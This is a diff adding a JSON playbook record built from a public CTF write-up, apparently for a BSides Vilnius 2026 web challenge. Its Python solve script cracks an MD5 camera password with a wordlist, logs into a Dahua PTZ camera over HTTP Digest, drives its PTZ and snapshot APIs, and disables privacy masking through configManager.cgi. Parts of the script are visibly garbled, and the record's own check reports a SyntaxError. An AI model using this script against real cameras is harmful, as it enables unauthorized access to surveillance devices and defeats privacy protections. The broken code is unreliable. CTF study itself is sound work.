@@ -1,0 +1,169 @@
+{
+  "id": "zebalive-ctf-writeups-7281d86ec9a6",
+  "technique_id": "TECH-84D79518A867FD67",
+  "name": "Operation (DroneOps PTZ Camera)",
+  "category": "web",
+  "schema_category": "web_exploitation",
+  "subcategory": "path_traversal",
+  "platform": "Unknown",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "http",
+    "https"
+  ],
+  "technologies": [
+    "Python"
+  ],
+  "description": "A leaked \"technician pack\" exposes a Dahua PTZ surveillance camera. I cracked the camera password from an MD5 \"verification value\", logged in over HTTP Digest, and recovered a QR-coded marker that was hidden behind a privacy mask and obscured by night-vision grain. The mask comes off via the config API, and the random per-frame IR noise is defeated by averaging many snapshots of a fixed PTZ preset — no need to wait for the time-gated \"color mode\". The denoised QR decodes to the flag.",
+  "concept": "Reproduce the documented solution for Operation (DroneOps PTZ Camera) and recover the flag.",
+  "objective": "Reproduce the documented solution for Operation (DroneOps PTZ Camera) and recover the flag.",
+  "prerequisites": [
+    "Python 3 (requests with HTTP Digest auth, numpy, opencv, Pillow, pyzbar) The Dahua HTTP API (snapshot.cgi, ptz.cgi, configManager.cgi) An English wordlist for the MD5 crack"
+  ],
+  "indicators": [
+    "Step 2: Three obstacles, three fixes — on one connection",
+    "Flag"
+  ],
+  "flag_method": {
+    "method": "← Back to BSides Vilnius 2026",
+    "location": "Flag",
+    "format": "BSIDES{...}"
+  },
+  "lessons_learned": [],
+  "source": {
+    "repository": "ZebaLive/ctf-writeups",
+    "url": "https://github.com/ZebaLive/ctf-writeups/blob/dbf15d82f8ec91bab6a2e1198691d8cfe38a7516/docs/2026/bsides-vilnius/web/operation/writeup.md",
+    "author": "ZebaLive",
+    "license": "MIT",
+    "path": "docs/2026/bsides-vilnius/web/operation/writeup.md",
+    "commit": "dbf15d82f8ec91bab6a2e1198691d8cfe38a7516",
+    "retrieved_at": "2026-11-25T15:26:15.144410+00:00",
+    "content_sha256": "34b4a773379adbbcf258d885e0c4123900d407f6a14e3f71bb6b599b28041d4e",
+    "usage_note": "Derived methodology; source repository license: MIT.",
+    "playbook_sha256": "48b024bd4f74a4320123a07cc2b3f62651212e8e528c1a5d3e320d435b4cd076",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 0,
+      "failed": 1,
+      "skipped": 0,
+      "failures": [
+        {
+          "step": 1,
+          "kind": "python",
+          "error": "python: SyntaxError: unmatched ')' (<step-1>, line 19)"
+        }
+      ]
+    },
+    "extractor_version": "2",
+    "source_urls": [
+      "https://github.com/ZebaLive/ctf-writeups/blob/dbf15d82f8ec91bab6a2e1198691d8cfe38a7516/docs/2026/bsides-vilnius/web/operation/writeup.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/ZebaLive/ctf-writeups/blob/dbf15d82f8ec91bab6a2e1198691d8cfe38a7516/docs/2026/bsides-vilnius/web/operation/writeup.md"
+  ],
+  "source_repository": "ZebaLive/ctf-writeups",
+  "author": "ZebaLive",
+  "license": "MIT",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 0/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-25T15:26:15.144514+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently executed. Static parse check: 0/1 snippets parsed; none executed.",
+  "when": {
+    "signals": [
+      "Operation (DroneOps PTZ Camera)",
+      "path_traversal",
+      "Unknown"
+    ],
+    "services": [
+      "http",
+      "https"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "step-2-three-obstacles-three-fixes-on-one-connection",
+      "phase": "analysis",
+      "title": "Step 2: Three obstacles, three fixes — on one connection",
+      "action": "First thought: \"The chat lists exactly three blockers, so this is really three small problems stacked on the same session.\" The 'short-term memory loss' line was the key constraint: PTZ position and auth state live per-TCP-connection, so everything has to ride one keep-alive requests.Session. The default view: random per-frame IR \"night grain\" buries everything — a single snapshot is unreadable.* 1. Persistent connection — a single session, so GotoPreset and snapshot share the same TCP connectio",
+      "purpose": "",
+      "precondition": "Python 3 (requests with HTTP Digest auth, numpy, opencv, Pillow, pyzbar) The Dahua HTTP API (snapshot.cgi, ptz.cgi, configManager.cgi) An English wordlist for the MD5 crack",
+      "command": "",
+      "code": "#!/usr/bin/env python3\n# Full solve: technician_pack.zip -> flag\nimport io, hashlib, zipfile, requests\nimport numpy as np, cv2\nfrom PIL import Image\nfrom requests.auth import HTTPDigestAuth\nfrom pyzbar.pyzbar import decode\n\nBASE = \"http://{target_ip}:8080\"\nVERIFICATION = \"1f00e9760053c2541d7cebf843a9a73a\"   # from incident_report_882_chat.md\n\n# --- 1. Crack MD5(password): dictionary word + year OR + two digits ---\nwords = [w.strip() for w in open(\"words.txt\") if w.strip()]   # any English wordlist\nsuffixes = [str(y) for y in range(1990, 2027)] + [\"%02d\" % i for i in range(100)]\npassword = <REDACTED_SECRET>\n    cand\n    for w in words for base in {w, w.capitalize(), w.upper()} for s in suffixes\n    if hashlib.md5((cand := base + s).encode()).hexdigest() == VERIFICATION\n)\nprint(\"[+] password:\", password)            # -> solar99\n\n# --- 2. Persistent Digest session (auth has \"short-term memory loss\") ---\ns = requests.Session()\ns.headers[\"Connection\"] = \"keep-alive\"\ns.auth = HTTPDigestAuth(\"dave\", password)   # admin is disabled; guard 'dave'\nassert s.get(f\"{BASE}/cgi-bin/magicBox.cgi?action=getSystemInfo\", timeout=15).ok\n\ndef goto(n):\n    s.get(f\"{BASE}/cgi-bin/ptz.cgi?action=start&channel=0\"\n          f\"&code=GotoPreset&arg1=0&arg2={n}&arg3=0\", timeout=15)\n\ndef frame():\n    r = s.get(f\"{BASE}/cgi-bin/snapshot.cgi\", timeout=25)\n    return np.asarray(Image.open(io.BytesIO(r.content)).convert(\"L\"), float)\n\n# --- 3. Locate masked preset (anomalous dark region) ---\ns.get(f\"{BASE}/cgi-bin/configManager.cgi?action=setConfig\"\n      f\"&PrivacyMasking[0][0].Enable=true\", timeout=15)\ndef avg(n, N=25):\n    goto(n)\n    return sum(frame() for _ in range(N)) / N\nmasked = max(range(1, 421), key=lambda n: (avg(n, 12)  283\nprint(\"[+] masked preset:\", masked)\n\n# --- 4. Disable mask, denoise by averaging, decode QR ---\ngoto(masked)\ns.get(f\"{BASE}/cgi-bin/configManager.cgi?action=setConfig\"\n      f\"&PrivacyMasking[0][0].Enable=false\", timeout=15)\nclean = avg(masked, 80).astype(\"uint8\")\nimg = Image.fromarray(clean)\n\n# auto-crop the bright sign, upscale, decode\n_, th = cv2.threshold(clean, 180, 255, cv2.THRESH_BINARY)\ncnts, _ = cv2.findContours(th, cv2.RETR_EXTERNAL, cv2.CHAIN_APPROX_SIMPLE)\nx, y, w, h = sorted((cv2.boundingRect(c) for c in cnts if cv2.boundingRect(c)[2] < 400),\n                    key=lambda b: -b[2] * b[3])[0]\ncrop = img.crop((x - 20, y - 20, x + w + 20, y + h + 20)).resize(((w + 40) * 5, (h + 40) * 5))\nprint(\"[+] FLAG:\", decode(crop)[0].data.decode())",
+      "language": "python",
+      "tool": "",
+      "expected": "[+] password: <REDACTED_SECRET>\n[+] masked preset: 283\n[+] FLAG: <REDACTED_FLAG>",
+      "next_step": "Flag",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "flag",
+      "phase": "flag_recovery",
+      "title": "Flag",
+      "action": "← Back to BSides Vilnius 2026\n\nDocumented artifact:\n<REDACTED_FLAG>",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "step-2-three-obstacles-three-fixes-on-one-connection",
+      "phase": "analysis",
+      "title": "Step 2: Three obstacles, three fixes — on one connection",
+      "action": "First thought: \"The chat lists exactly three blockers, so this is really three small problems stacked on the same session.\" The 'short-term memory loss' line was the key constraint: PTZ position and auth state live per-TCP-connection, so everything has to ride one keep-alive requests.Session. The default view: random per-frame IR \"night grain\" buries everything — a single snapshot is unreadable.* 1. Persistent connection — a single session, so GotoPreset and snapshot share the same TCP connectio",
+      "purpose": "",
+      "precondition": "Python 3 (requests with HTTP Digest auth, numpy, opencv, Pillow, pyzbar) The Dahua HTTP API (snapshot.cgi, ptz.cgi, configManager.cgi) An English wordlist for the MD5 crack",
+      "command": "",
+      "code": "#!/usr/bin/env python3\n# Full solve: technician_pack.zip -> flag\nimport io, hashlib, zipfile, requests\nimport numpy as np, cv2\nfrom PIL import Image\nfrom requests.auth import HTTPDigestAuth\nfrom pyzbar.pyzbar import decode\n\nBASE = \"http://{target_ip}:8080\"\nVERIFICATION = \"1f00e9760053c2541d7cebf843a9a73a\"   # from incident_report_882_chat.md\n\n# --- 1. Crack MD5(password): dictionary word + year OR + two digits ---\nwords = [w.strip() for w in open(\"words.txt\") if w.strip()]   # any English wordlist\nsuffixes = [str(y) for y in range(1990, 2027)] + [\"%02d\" % i for i in range(100)]\npassword = <REDACTED_SECRET>\n    cand\n    for w in words for base in {w, w.capitalize(), w.upper()} for s in suffixes\n    if hashlib.md5((cand := base + s).encode()).hexdigest() == VERIFICATION\n)\nprint(\"[+] password:\", password)            # -> solar99\n\n# --- 2. Persistent Digest session (auth has \"short-term memory loss\") ---\ns = requests.Session()\ns.headers[\"Connection\"] = \"keep-alive\"\ns.auth = HTTPDigestAuth(\"dave\", password)   # admin is disabled; guard 'dave'\nassert s.get(f\"{BASE}/cgi-bin/magicBox.cgi?action=getSystemInfo\", timeout=15).ok\n\ndef goto(n):\n    s.get(f\"{BASE}/cgi-bin/ptz.cgi?action=start&channel=0\"\n          f\"&code=GotoPreset&arg1=0&arg2={n}&arg3=0\", timeout=15)\n\ndef frame():\n    r = s.get(f\"{BASE}/cgi-bin/snapshot.cgi\", timeout=25)\n    return np.asarray(Image.open(io.BytesIO(r.content)).convert(\"L\"), float)\n\n# --- 3. Locate masked preset (anomalous dark region) ---\ns.get(f\"{BASE}/cgi-bin/configManager.cgi?action=setConfig\"\n      f\"&PrivacyMasking[0][0].Enable=true\", timeout=15)\ndef avg(n, N=25):\n    goto(n)\n    return sum(frame() for _ in range(N)) / N\nmasked = max(range(1, 421), key=lambda n: (avg(n, 12)  283\nprint(\"[+] masked preset:\", masked)\n\n# --- 4. Disable mask, denoise by averaging, decode QR ---\ngoto(masked)\ns.get(f\"{BASE}/cgi-bin/configManager.cgi?action=setConfig\"\n      f\"&PrivacyMasking[0][0].Enable=false\", timeout=15)\nclean = avg(masked, 80).astype(\"uint8\")\nimg = Image.fromarray(clean)\n\n# auto-crop the bright sign, upscale, decode\n_, th = cv2.threshold(clean, 180, 255, cv2.THRESH_BINARY)\ncnts, _ = cv2.findContours(th, cv2.RETR_EXTERNAL, cv2.CHAIN_APPROX_SIMPLE)\nx, y, w, h = sorted((cv2.boundingRect(c) for c in cnts if cv2.boundingRect(c)[2] < 400),\n                    key=lambda b: -b[2] * b[3])[0]\ncrop = img.crop((x - 20, y - 20, x + w + 20, y + h + 20)).resize(((w + 40) * 5, (h + 40) * 5))\nprint(\"[+] FLAG:\", decode(crop)[0].data.decode())",
+      "language": "python",
+      "tool": "",
+      "expected": "[+] password: <REDACTED_SECRET>\n[+] masked preset: 283\n[+] FLAG: <REDACTED_FLAG>",
+      "next_step": "Flag",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "flag",
+      "phase": "flag_recovery",
+      "title": "Flag",
+      "action": "← Back to BSides Vilnius 2026\n\nDocumented artifact:\n<REDACTED_FLAG>",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-25T15:26:15.222182+00:00",
+  "updated_at": "2026-11-25T16:19:47.647046+00:00"
+}
